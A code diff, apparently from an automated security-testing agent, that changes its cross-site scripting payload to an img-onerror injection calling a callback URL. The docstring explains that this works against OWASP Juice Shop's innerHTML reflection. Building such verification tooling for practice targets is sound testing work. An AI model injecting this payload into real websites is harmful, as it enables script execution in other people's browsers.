@@ -15,8 +15,13 @@ from agent.verifier import VerifyResult
 
 
 def xss_payload(callback_url: str) -> str:
-    """A context-light payload that proves execution by calling home."""
-    return f'<script>fetch("{callback_url}")</script>'
+    """A context-light payload that proves execution by calling home.
+
+    Juice Shop reflects the search term into the DOM with innerHTML. A plain
+    <script> element inserted that way never runs, so we use an <img> whose
+    onerror handler fires as soon as the broken image is parsed.
+    """
+    return f'<img src=x onerror=\'fetch("{callback_url}")\'>'
 
 
 def verify_xss(target_url: str, listener, inject, timeout: float = 8.0) -> VerifyResult:
